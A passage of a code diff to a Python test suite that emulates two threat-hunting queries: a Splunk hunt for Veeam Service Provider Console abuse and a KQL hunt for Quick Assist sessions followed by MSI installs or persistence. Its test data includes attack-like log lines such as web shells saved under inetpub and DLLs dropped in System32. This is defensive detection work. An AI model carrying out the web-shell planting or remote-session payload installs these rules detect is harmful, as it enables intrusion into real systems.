+     r'"C:\Users\raj k\AppData\Local\Tools\node.exe" "C:\Users\raj k\src\opencode\cli.js" --auto -f "C:\Users\raj k\AppData\Local\notes.md"', "cmd.exe", "cmd", "pwsh.exe", None, None),
     # Cypress (Electron) and Bun/Deno launch browsers directly, like node
     ("chrome.exe", CHROME, '"%s" --headless=new --remote-debugging-port=53120 --load-extension=C:\\Users\\ci\\AppData\\Local\\Temp\\cypress\\extension' % CHROME,
      "Cypress.exe", "", "node.exe", None, None),
@@ -2341,7 +3028,7 @@ def vspc_spl(events, spl=None, rows_out=None):
     Returns one finding label (or None) per input event."""
     spl = spl or _read(VSPC_SPL)
     assert spl, "VSPC SPL hunt missing"
-    pre, post = spl.split("| eventstats", 1)
+    pre, post = spl.split("| streamstats", 1)
     names = {k: [f.strip() for f in v.split(",") if f.strip() != '""']
              for k, v in re.findall(r"(parent|child|cmdline)=(?:lower\()?coalesce\(([^)]*)\)", spl)}
     assert set(names) == {"parent", "child", "cmdline"}, names
@@ -2370,10 +3057,14 @@ def vspc_spl(events, spl=None, rows_out=None):
         if any(r.get(s.strip()) for s in sigs):
             r.setdefault("agent_guid", "-")  # fillnull after the row filter
             rows.append(r)
+    rows.sort(key=lambda r: (r["_time"], -r["sig_cert_fail"]))
+    last = {}
     for r in rows:
-        fails = [p["t"] for p in rows if p.get("sig_cert_fail") and p["host"] == r["host"] and p["agent_guid"] == r["agent_guid"]]
-        if fails:
-            r["first_fail"] = min(fails)
+        k = (r["host"], r["agent_guid"])
+        if r["sig_cert_fail"]:
+            last[k] = r["_time"]
+        if k in last:
+            r["last_fail"] = last[k]
         _spl_eval_flags(post, r)
     out = [None] * len(events)
     for r in rows:
@@ -2414,7 +3105,8 @@ def test_vspc_spl_log_signals():
     for raw in (r"2026-12-01 Saving file C:\Program Files\Veeam\Availability Console\Web UI\x.aspx", r"2026-12-01 Saving file C:\Windows\Temp\svc.exe",
                 r"Saving file to C:\inetpub\wwwroot\shell.aspx", r"Saving file as C:\ProgramData\..\Windows\Temp\a.exe",
                 r'Saving file into "C:\Windows\System32\evil.dll"', r"Saving file update.zip to C:\inetpub\wwwroot\s.aspx",
-                r"Saving file name=C:\inetpub\wwwroot\s.aspx"):
+                r"Saving file name=C:\inetpub\wwwroot\s.aspx", r"Saving file C:\Program Files (x86)\..\a.txt",
+                r"Saving file C:\Program Files (x86)\Veeam\Web UI\x.aspx"):
         got = vspc_spl([_vlog(raw)])[0]
         assert got and "saving file" in got.lower(), (raw, got)
 
@@ -2465,13 +3157,37 @@ def test_vspc_spl_cert_failure_then_issuance():
         assert vspc_spl([_vlog(f"Certificate validation failed for agent {G1}", t=0), _vlog(i, t=60)])[1], i
     # other issuance wordings
     for i in (f"Issued a new certificate for agent {G1}", f"Certificate for agent {G1} has been issued",
-              f"Agent {G1} certificate issued successfully", f"Issuing agent certificate for {G1}"):
+              f"Agent {G1} certificate issued successfully", f"Issuing agent certificate for {G1}",
+              f"Agent {G1} was issued with a new certificate"):
         assert vspc_spl([_vlog(f"Certificate validation failed for agent {G1}", t=0), _vlog(i, t=60)])[1], i
     # multi-line .NET exception events: the failure word is on a later line
     for f in (f"Certificate validation for agent {G1}\nSystem.Exception: failed",
               f"Error Failed to accept connection from agent {G1}\r\nSystem.Security.Authentication.AuthenticationException: "
               "The remote certificate is invalid according to the validation procedure."):
         assert vspc_spl([_vlog(f, t=0), _vlog(f"Certificate issued to agent {G1}", t=60)])[1], f
+    # an old failure of the same GUID does not hide a later pair; rows arrive newest first in Splunk
+    old, new = _vlog(f"Certificate validation failed for agent {G1}", t=0), _vlog(f"Certificate validation failed for agent {G1}", t=90000)
+    assert vspc_spl([_vlog(f"Certificate issued to agent {G1}", t=90060), new, old])[0]
+    # "not" elsewhere in a real issuance or channel line
+    for i in (f"Replacing channel for agent {G1}: certificate not issued by VSPC CA", f"Certificate not issued by trusted CA, issued new certificate for agent {G1}",
+              f"Certificate issued for agent {G1} (Not Before: 2026-12-01)", f"Old certificate not valid, issued new certificate for agent {G1}"):
+        assert vspc_spl([old, _vlog(i, t=60)])[1], i
+
+
+def test_vspc_spl_failed_issuance_is_no_issuance():
+    fail = _vlog(f"Certificate validation failed for agent {G1}", t=0)
+    for i in (f"Agent {G1} certificate validation error: certificate issued to CN=x is not trusted", f"Error issuing certificate for agent {G1}",
+              f"Error while issuing certificate for agent {G1}", f"Unable to issue certificate for agent {G1}", f"Not issuing certificate for agent {G1}",
+              f"An issue occurred with the certificate of agent {G1}"):
+        assert not any(vspc_spl([_vlog(i)]) + vspc_spl([fail, _vlog(i, t=60)])), i
+    # one entry with the failure and a real replacement is a chain on its own
+    for i in (f"Agent {G1}: certificate invalid, validation error, issued new certificate", f"Agent {G1}: certificate validation error, replacing channel",
+              f"Agent {G1}: certificate validation error\nchannel was replaced"):
+        assert vspc_spl([_vlog(i)])[0], i
+    assert not vspc_spl([_vlog(f"Agent {G1}: certificate validation error, unable to issue new certificate")])[0]
+    for i in (f"Previous issue with certificate resolved, certificate issued for agent {G1}", f"Previous error cleared, issuing certificate for agent {G1}", f"Issue new certificate with thumbprint AB12 for agent {G1}",
+              f"Unable to reuse the old certificate, issued new certificate for agent {G1}"):
+        assert vspc_spl([fail, _vlog(i, t=60)])[1], i
 
 
 def test_vspc_spl_benign_logs():
@@ -2505,6 +3221,15 @@ def test_vspc_spl_benign_logs():
         [_vlog(r"Saving file C:\ProgramData\Veeam\Reports\Monthly report.pdf (template from report.config)")],
         [_vlog("Saving file C:\\ProgramData\\Veeam\\Reports\\r.pdf failed\n   at Veeam.AC.Reporting.ReportSaver.Save(String path)\n   at Veeam.AC.Reporting.dll")],
         [_vlog(f"Agent {G1}: certificate verification succeeded", t=0), issue],
+        # nothing was issued
+        *([_vlog(f"Certificate validation failed for agent {G1}", t=0), _vlog(raw, t=60)] for raw in (
+            f"Certificate for agent {G1} was not issued", f"Certificate for agent {G1} has not yet been issued",
+            f"Cannot issue certificate for agent {G1}", f"Issue with the certificate of agent {G1}",
+            f"Certificate of agent {G1} was not issued by a trusted certificate authority",
+            f"Client certificate issued by untrusted certificate authority, agent {G1}")),
+        [_vlog(f"Agent {G1}: certificate validation error: issued by untrusted certificate authority")],  # one line is not a chain
+        # a folder name in brackets is part of the path, a remark in brackets is not
+        [_vlog(r"Saving file C:\Program Files (x86)\Veeam\r.pdf (template from report.config)")],
     ]
     for ev in benign:
         assert not any(vspc_spl(ev)), (ev, vspc_spl(ev))
@@ -2571,8 +3296,9 @@ def test_vspc_spl_benign_processes():
 def test_vspc_spl_structure():
     spl = _read(VSPC_SPL)
     assert spl, "VSPC SPL hunt missing"
-    assert spl.index("| where sig_") < spl.index("| fillnull") < spl.index("| eventstats")
-    _pin(spl, "| eventstats min(fail_t) AS first_fail BY host, agent_guid")  # the emulator groups by hand
+    assert spl.index("| where sig_") < spl.index("| fillnull") < spl.index("| sort 0 ") < spl.index("| streamstats")
+    _pin(spl, "| eval fail_t=if(sig_cert_fail=1, _time, null())\n| sort 0 _time, - sig_cert_fail\n"  # the emulator sorts and groups by hand
+         "| streamstats max(fail_t) AS last_fail BY host, agent_guid\n")
     assert "sourcetype=" not in spl and 'source="*Sysmon/Operational"' in spl and 'source="*WinEventLog:Security"' in spl
     assert "ioc" not in spl.lower()  # no IOCs were published: behaviour only
 
@@ -2940,7 +3666,7 @@ def qasp_reg(t, data, key="Run", dev="ws1", action="RegistryValueSet"):
 
 
 def qasp_kql(events, src=None):
-    """Emulate the Quick Assist KQL hunt; returns [(device, session start, severity, kinds)]. t is minutes."""
+    """Emulate the Quick Assist KQL hunt; returns [(device, session start, severity, kinds, first signal, last signal)]. t is minutes."""
     kql = src or _read(QASP_REL)
     assert kql, "Quick Assist KQL hunt missing"
     rx = dict(re.findall(r'let (\w+Rx) = @"(.*?)";', kql))
@@ -2974,6 +3700,7 @@ def qasp_kql(events, src=None):
         'Signals = make_set_if(Kind, Kind != "Context")',
         'by DeviceId, DeviceName, SessionStart',
         '| where AloneCount > 0',
+        'FirstSignal = minif(Timestamp, Kind != "Context")', 'LastSignal = maxif(Timestamp, Kind != "Context")',
         'Severity = case(SignalCount >= 3, "critical", SignalCount == 2, "high", "medium")')
     starts, session, rows = [], {}, {}
     for e in sorted((e for e in events if e.get("file", "").lower() == "quickassist.exe" and e["dev"].lower() not in excluded), key=lambda e: (e["dev"], e["t"])):
@@ -2998,11 +3725,12 @@ def qasp_kql(events, src=None):
             continue
         for dev, t in starts:
             if dev == e["dev"] and 0 <= e["t"] - t <= window:
-                row = rows.setdefault((dev, session[dev, t]), [set(), False])
+                row = rows.setdefault((dev, session[dev, t]), [set(), False, []])
                 row[1] = row[1] or bool(alone)
                 if kind != "Context":
                     row[0].add(kind)
-    return [(dev, s, "critical" if len(k) >= 3 else "high" if len(k) == 2 else "medium", sorted(k)) for (dev, s), (k, alone) in sorted(rows.items()) if alone]
+                    row[2].append(e["t"])
+    return [(dev, s, "critical" if len(k) >= 3 else "high" if len(k) == 2 else "medium", sorted(k), min(ts), max(ts)) for (dev, s), (k, alone, ts) in sorted(rows.items()) if alone]
 
 
 QASP_QA = r"C:\Program Files\WindowsApps\MicrosoftCorporationII.QuickAssist_2.0.30.0_x64__8wekyb3d8bbwe\QuickAssist.exe"
@@ -3017,7 +3745,7 @@ def _qasp_msi(t, path=r"C:\Users\bob\Downloads\z2026v.msi", dev="ws1"):
 def _qasp_one(*events):  # events after a Quick Assist start at t=0 -> (severity, kinds) or None
     rows = qasp_kql([qasp_proc(0, QASP_QA), *events])
     assert len(rows) <= 1, rows
-    return rows[0][2:] if rows else None
+    return rows[0][2:4] if rows else None
 
 
 def test_quick_assist_unit42_timeline():
@@ -3032,6 +3760,8 @@ def test_quick_assist_unit42_timeline():
 
 def test_quick_assist_single_signals():
     for e in [
+        *[qasp_proc(5, QASP_SYS + "msiexec.exe", "msiexec " + a) for a in (r"/iC:\Users\eva\a.msi", r"-i C:\Users\eva\a.msi /qn", r'/package "C:\Users\eva\My Files\a.msi"',
+                                                                         r"/a C:\Users\eva\a.msi", r"/fvomus C:\Windows\Temp\a.msi", r'"/i" "C:\Users\eva\a.msi"')],
         _qasp_msi(5), _qasp_msi(5, r"C:\ProgramData\x\a.msi"), qasp_proc(5, QASP_SYS + "msiexec.exe", r"msiexec /qn /i C:\Users\bob\AppData\Local\Temp\a.msi"),
         qasp_proc(5, QASP_LOCAL + r"x\core.exe", orig="node.exe"), qasp_proc(5, r"C:\Users\bob\Downloads\update.exe", orig="python.exe"),
         *[qasp_proc(5, r"C:\Users\bob\AppData\Roaming\x\update.exe", orig=o) for o in ("bun.exe", "pythonw.exe", "java.exe", "javaw.exe")],
@@ -3060,6 +3790,8 @@ def test_quick_assist_sessions():
     assert qasp_kql([qa(0), _qasp_msi(61)]) == []
     assert qasp_kql([qa(0), _qasp_msi(5, dev="ws2")]) == []
     assert qasp_kql([_qasp_msi(5)]) == []
+    ip = QASP_SYS + "ipconfig.exe"  # context tools do not move the signal times
+    assert qasp_kql([qa(0), qasp_proc(2, ip), _qasp_msi(5), _qasp_msi(8), qasp_proc(9, ip)])[0][4:] == (5, 8)
     assert [r[0] for r in qasp_kql([qa(0), qa(1, "ws2"), _qasp_msi(5), _qasp_msi(5, dev="ws2")])] == ["ws1", "ws2"]
     allowed = _read(QASP_REL).replace("let ExcludedDevices = dynamic([]);", 'let ExcludedDevices = dynamic(["WS1"]);')
     assert '"WS1"' in allowed and [r[0] for r in qasp_kql([qa(0), qa(1, "ws2"), _qasp_msi(5), _qasp_msi(5, dev="ws2")], allowed)] == ["ws2"]
@@ -3088,6 +3820,9 @@ def test_quick_assist_benign():
         qasp_reg(5, r'"C:\Program Files\Microsoft\Edge\Application\msedge.exe" --app=https://mail.example.com'),  # web app autostart
         qasp_reg(5, r'"C:\Program Files\PowerShell Universal\Universal.Server.exe" --tray'), qasp_reg(5, QASP_LOCAL + "x.exe", key="RunMRU"),
         qasp_reg(5, QASP_LOCAL + "x.exe", action="RegistryValueDeleted"),
+        *[qasp_proc(5, QASP_SYS + "msiexec.exe", "msiexec " + a) for a in (  # removal
+            r"/x C:\Users\eva\Downloads\editor.msi", r'/qn /X "C:\Users\eva\Downloads\editor.msi"', r"/uninstall C:\Users\eva\Downloads\editor.msi /quiet", r"/forcerestart /xC:\Users\eva\Downloads\editor.msi",
+            r'"/x" "C:\Users\eva\Downloads\editor.msi"')],
         _qasp_msi(5, r"\\fs01\software\agent.msi"), qasp_proc(5, QASP_SYS + "msiexec.exe", r"msiexec /l*v C:\Users\bob\log.txt /i D:\pkg\a.msi"),
         qasp_proc(5, QASP_SYS + "msiexec.exe", r"msiexec /i D:\pkg\a.msi /l*v C:\Users\bob\a.msi.log"), qasp_proc(5, QASP_SYS + "msiexec.exe", "msiexec.exe /V"),
         qasp_proc(5, QASP_SYS + "schtasks.exe", r'schtasks /create /tn x /tr "C:\Users\bob\x.exe" /sc daily'),
